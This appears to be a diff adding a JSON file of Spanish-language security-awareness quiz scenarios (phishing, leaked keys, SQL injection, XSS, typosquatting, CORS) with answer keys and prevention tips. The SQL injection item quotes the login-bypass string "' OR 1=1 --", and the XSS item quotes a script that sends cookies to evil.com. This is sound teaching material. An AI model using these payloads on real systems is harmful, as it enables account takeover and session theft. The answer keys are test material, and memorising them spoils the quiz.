@@ -1,0 +1,182 @@
+[
+  {
+    "id": "phishing-ceo",
+    "title": "El CEO te pide gift cards urgente",
+    "severity": "SEV-2",
+    "description": "Llega un correo de 'ceo.empresa@gmai1.com': 'Necesito 10 gift cards de $50 YA, estoy en reunión, no me llames 🙏'.",
+    "options": [
+      "Comprarlas rápido, es el jefe",
+      "Responder el correo pidiendo confirmación",
+      "Verificar por otro canal (Slack/teléfono) y reportarlo como phishing",
+      "Reenviarlo a todo el equipo para que alguien lo resuelva"
+    ],
+    "correct": 2,
+    "concept": "Phishing / Business Email Compromise",
+    "explanation": "Urgencia + autoridad + dominio raro (gmai1 con un '1') = phishing de manual. Responder al mismo correo solo confirma al atacante que tu cuenta está viva.",
+    "prevention": "Verifica siempre por un canal distinto, revisa el dominio real del remitente y reporta al equipo de seguridad.",
+    "fun_fact": "El fraude BEC le cuesta a las empresas miles de millones de dólares al año según el FBI (IC3): es más rentable que el ransomware.",
+    "realm": "aire"
+  },
+  {
+    "id": "aws-key-commit",
+    "title": "Tu AWS key está en GitHub (público)",
+    "severity": "SEV-1",
+    "description": "Hiciste 'git add .' con el .env incluido y pusheaste a un repo público. Hace 4 minutos. Ya hay 37 instancias minando cripto en tu cuenta.",
+    "options": [
+      "Borrar el archivo en un nuevo commit y listo",
+      "Revocar/rotar la clave de inmediato y luego limpiar el historial",
+      "Hacer el repo privado y rezar",
+      "Cambiarle el nombre al archivo a .env.old"
+    ],
+    "correct": 1,
+    "concept": "Secretos en el control de versiones",
+    "explanation": "Un nuevo commit no borra el historial: la clave sigue ahí. Los bots escanean GitHub en segundos buscando credenciales.",
+    "prevention": "Pon .env en .gitignore, usa secret scanning y pre-commit hooks (gitleaks), y ante una fuga: ROTAR primero, limpiar después.",
+    "fun_fact": "Investigaciones han mostrado que claves filtradas en GitHub pueden ser explotadas en menos de un minuto tras el push.",
+    "realm": "fuego"
+  },
+  {
+    "id": "sql-injection-login",
+    "title": "Alguien se llama ' OR 1=1 --",
+    "severity": "SEV-1",
+    "description": "Un usuario entró al panel de admin con el username \"' OR 1=1 --\". Tu query era: \"SELECT * FROM users WHERE name='\" + input + \"'\".",
+    "options": [
+      "Bloquear el carácter ' en el frontend",
+      "Usar consultas parametrizadas / prepared statements",
+      "Pasar el input a mayúsculas",
+      "Agregar un captcha"
+    ],
+    "correct": 1,
+    "concept": "SQL Injection",
+    "explanation": "Concatenar input del usuario en SQL permite que ese input se convierta en código. La validación en el frontend se salta con un curl.",
+    "prevention": "Consultas parametrizadas, ORM/query builders, mínimo privilegio en la DB y nunca confiar en el cliente.",
+    "fun_fact": "SQL Injection lleva más de 25 años existiendo y sigue apareciendo en el OWASP Top 10 (dentro de 'Injection').",
+    "realm": "agua"
+  },
+  {
+    "id": "xss-comments",
+    "title": "Los comentarios ahora ejecutan JavaScript",
+    "severity": "SEV-2",
+    "description": "Alguien comentó <script>fetch('evil.com?c='+document.cookie)</script> y tu app lo renderiza con innerHTML. Todos los que leen el post están regalando su sesión.",
+    "options": [
+      "Escapar/sanitizar el output y evitar innerHTML con datos de usuarios",
+      "Borrar ese comentario y seguir igual",
+      "Ocultar los comentarios con CSS",
+      "Pedirle amablemente al usuario que no lo haga más"
+    ],
+    "correct": 0,
+    "concept": "Cross-Site Scripting (XSS)",
+    "explanation": "Si insertas HTML de usuarios sin escapar, el navegador lo ejecuta como código de tu propia página.",
+    "prevention": "Escapa el output (React lo hace por defecto), evita dangerouslySetInnerHTML, usa DOMPurify, cookies HttpOnly y una Content-Security-Policy.",
+    "fun_fact": "El gusano 'Samy' (2005) usó XSS en MySpace y sumó más de un millón de amigos en menos de 20 horas.",
+    "realm": "agua"
+  },
+  {
+    "id": "public-bucket",
+    "title": "El bucket 'backups-prod' es público",
+    "severity": "SEV-1",
+    "description": "Un periodista te escribe: 'Hola, ¿sabían que su bucket con 2 millones de RUTs está abierto? ¿Comentarios?'.",
+    "options": [
+      "Responderle al periodista primero",
+      "Renombrar el bucket a 'no-mirar'",
+      "Cerrar el acceso público, revisar logs de acceso y escalar a seguridad/legal",
+      "Borrar el bucket completo sin revisar nada"
+    ],
+    "correct": 2,
+    "concept": "Mala configuración de almacenamiento en la nube",
+    "explanation": "Contener primero (cerrar acceso), luego investigar (logs: ¿quién descargó qué?) y notificar según la ley. Borrar todo destruye evidencia.",
+    "prevention": "Bloquear acceso público por defecto, políticas de mínimo privilegio, y en Supabase Storage usar buckets privados + RLS.",
+    "fun_fact": "La 'security misconfiguration' es una de las causas más comunes de filtraciones masivas en la nube.",
+    "realm": "tierra"
+  },
+  {
+    "id": "rls-off",
+    "title": "Cualquiera puede leer la tabla 'salaries'",
+    "severity": "SEV-1",
+    "description": "Tu app usa la anon key en el frontend (normal) pero la tabla 'salaries' no tiene Row Level Security. Un intern la abrió desde la consola del navegador.",
+    "options": [
+      "Esconder la anon key en una variable con otro nombre",
+      "Activar RLS y crear políticas que limiten quién lee qué",
+      "Ofuscar el JavaScript",
+      "Cambiar el nombre de la tabla a 'x_s_9'"
+    ],
+    "correct": 1,
+    "concept": "Control de acceso / Row Level Security",
+    "explanation": "La anon key es pública por diseño. Lo que protege tus datos son las políticas RLS en la base de datos, no esconder la clave.",
+    "prevention": "Activa RLS en toda tabla expuesta, escribe políticas explícitas y nunca uses la service_role key en el cliente.",
+    "fun_fact": "Broken Access Control es el #1 del OWASP Top 10 2021.",
+    "realm": "tierra"
+  },
+  {
+    "id": "password-123",
+    "title": "La contraseña del admin es 'admin123'",
+    "severity": "SEV-2",
+    "description": "Un bot probó 'admin/admin123' en tu login a las 3 AM y entró al primer intento. El post-it en el monitor también decía lo mismo.",
+    "options": [
+      "Cambiarla a 'admin1234'",
+      "Activar MFA, rate limiting y usar contraseñas largas desde un gestor",
+      "Esconder la página de login en /admin-secreto",
+      "Pedir que cambien la clave cada semana"
+    ],
+    "correct": 1,
+    "concept": "Credenciales débiles / fuerza bruta",
+    "explanation": "Los bots prueban listas de contraseñas comunes todo el día. Sin límite de intentos ni MFA, es cuestión de tiempo.",
+    "prevention": "MFA, rate limiting / bloqueo por intentos, gestor de contraseñas y frases largas. Cambiarla seguido sin motivo empeora las contraseñas.",
+    "fun_fact": "'123456' aparece año tras año en los rankings de contraseñas más usadas del mundo.",
+    "realm": "aire"
+  },
+  {
+    "id": "npm-typosquat",
+    "title": "Instalaste 'reactt' (con doble t)",
+    "severity": "SEV-2",
+    "description": "npm install reactt. Funciona igual... pero su postinstall subió tus variables de entorno a un servidor random.",
+    "options": [
+      "Desinstalarlo y no decir nada",
+      "Quitar el paquete, rotar los secretos expuestos y revisar el lockfile",
+      "Seguir usándolo porque funciona",
+      "Instalar 'reacttt' para comparar"
+    ],
+    "correct": 1,
+    "concept": "Ataques a la cadena de suministro (typosquatting)",
+    "explanation": "Paquetes con nombres casi iguales a los populares pueden ejecutar código al instalarse. Si se ejecutó, asume que tus secretos se filtraron.",
+    "prevention": "Revisa nombres y autores, usa lockfiles, npm audit / herramientas de SCA, y considera --ignore-scripts en CI.",
+    "fun_fact": "En 2018 el paquete event-stream fue comprometido para robar billeteras de cripto: tenía millones de descargas semanales.",
+    "realm": "fuego"
+  },
+  {
+    "id": "logs-passwords",
+    "title": "Los logs guardan contraseñas en texto plano",
+    "severity": "SEV-3",
+    "description": "Para debuggear pusiste console.log(req.body) en el login. Hace 6 meses. Los logs se comparten con 3 proveedores externos.",
+    "options": [
+      "Borrar el console.log, purgar los logs afectados y forzar cambio de contraseñas",
+      "Dejarlo, total nadie lee los logs",
+      "Encriptar el monitor",
+      "Cambiar console.log por console.info"
+    ],
+    "correct": 0,
+    "concept": "Exposición de datos sensibles en logs",
+    "explanation": "Los logs se copian, se exportan y los lee mucha gente. Cualquier secreto ahí está, en la práctica, filtrado.",
+    "prevention": "Nunca loguees cuerpos completos de requests, aplica redacción (masking) de campos sensibles y revisa qué sale a terceros.",
+    "fun_fact": "Varias grandes tecnológicas han tenido que pedir a millones de usuarios cambiar su contraseña por haberlas guardado en logs internos.",
+    "realm": "tierra"
+  },
+  {
+    "id": "cors-star",
+    "title": "CORS: Access-Control-Allow-Origin: * con credenciales",
+    "severity": "SEV-3",
+    "description": "Para que 'deje de dar error' configuraste CORS para aceptar cualquier origen y reflejas el Origin con credenciales. Ahora cualquier sitio puede hablar con tu API como el usuario logueado.",
+    "options": [
+      "Permitir solo orígenes conocidos (allowlist) y revisar qué endpoints usan cookies",
+      "Desactivar CORS en el navegador",
+      "Agregar más asteriscos",
+      "Mover la API a otro puerto"
+    ],
+    "correct": 0,
+    "concept": "Configuración insegura de CORS",
+    "explanation": "CORS es una relajación controlada de la Same-Origin Policy. Abrirla para todos con credenciales permite que sitios maliciosos lean respuestas privadas.",
+    "prevention": "Allowlist de orígenes, no reflejar el Origin a ciegas y usar tokens en headers en vez de cookies cuando se pueda.",
+    "fun_fact": "CORS no protege tu servidor: protege al usuario en su navegador. Un curl ignora CORS completamente.",
+    "realm": "aire"
+  }
+]
